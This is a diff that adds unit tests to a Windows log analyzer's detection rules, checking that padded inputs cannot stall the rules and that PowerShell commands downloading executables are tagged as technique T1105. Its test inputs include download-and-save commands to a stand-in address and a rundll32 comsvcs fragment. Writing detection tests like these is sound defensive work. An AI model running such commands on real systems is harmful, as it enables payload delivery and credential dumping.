@@ -379,6 +379,39 @@ namespace LogAnalyzer.UI.Tests
             Assert.Equal("T1136", EventRules.Judge(AccountCreated("ion", domain: "LAB"))!.Technique);
         }
 
+        /// <summary>The live rules run between two refreshes of the window: whoever writes a text only to keep them busy must not be able to freeze it. Every text here has 32,000 characters.</summary>
+        [Fact]
+        public void A_text_made_only_to_keep_the_rules_busy_is_read_quickly()
+        {
+            static string Of(string words) => string.Concat(Enumerable.Repeat(words, 32000 / words.Length));
+            string spaces = Of(" "), lines = Of("\n");
+            var watch = System.Diagnostics.Stopwatch.StartNew();
+            ParsedEvent[] events =
+            [
+                Script(Of("DownloadString ")), Script(Of("iwr ")), Script(Of("iwr -OutFile a ")), Script($"DownloadFile({spaces}x"), Script($"'a','b','c'; &{spaces}x"),
+                Script(Of("eyJ")), Started(@"C:\Program Files\t\a.exe", "a.exe " + Of("eyJ-")), Started(Sys32 + "rundll32.exe", $"rundll32.exe comsvcs{spaces}x"),
+                MessageOnly(Event(4104, PowerShell, "Microsoft-Windows-PowerShell/Operational", lines + "x", "")),
+                MessageOnly(Event(4104, PowerShell, "Microsoft-Windows-PowerShell/Operational", $"Creating Scriptblock text (1 of 1):{lines}x", "")),
+                MessageOnly(Event(10, Sysmon, "Microsoft-Windows-Sysmon/Operational", $"Process accessed:{lines}x", "")),
+            ];
+            foreach (var e in events)
+                for (int i = 0; i < 3; i++) EventRules.Judge(e);
+            new AnomalyDetectionEngine().DetectAnomalies(events);
+            Assert.True(watch.Elapsed < TimeSpan.FromSeconds(6), $"{events.Length} texts took {watch.Elapsed.TotalSeconds:0.0} s");
+        }
+
+        /// <summary>The name of the file is one word or one text in quotation marks, and the line can go on after a `.</summary>
+        [Theory]
+        [InlineData("Invoke-WebRequest -Uri http://203.0.113.7/a `\r\n  -OutFile C:\\t\\a.exe", "T1105")]
+        [InlineData("iwr http://203.0.113.7/a -OutFile \"C:\\Program Files\\t\\a.exe\"", "T1105")]
+        [InlineData("(New-Object Net.WebClient).DownloadFile('http://203.0.113.7/a','C:\\t\\a.ps1')", "T1105")]
+        [InlineData("iwr https://intranet.example.invalid/date -OutFile C:\\t\\date.csv -UserAgent inventar.ps1", null)]
+        [InlineData("iwr https://intranet.example.invalid/app.map -OutFile C:\\t\\app.js.map", null)]
+        [InlineData("(New-Object Net.WebClient).DownloadFile('https://intranet.example.invalid/a','C:\\t\\app.js.map')", null)]
+        [InlineData("iwr https://intranet.example.invalid/a -OutFile C:\\t\\a.txt\r\n$name = 'x'; Copy-Item a -Destination C:\\t\\a.exe", null)]
+        public void A_program_brought_from_the_network_is_told_by_the_file_it_is_saved_in(string text, string? technique) =>
+            Assert.Equal(technique, EventRules.Judge(Script(text))?.Technique);
+
         [Fact]
         public void A_name_that_would_turn_the_sentence_around_is_made_visible()
         {
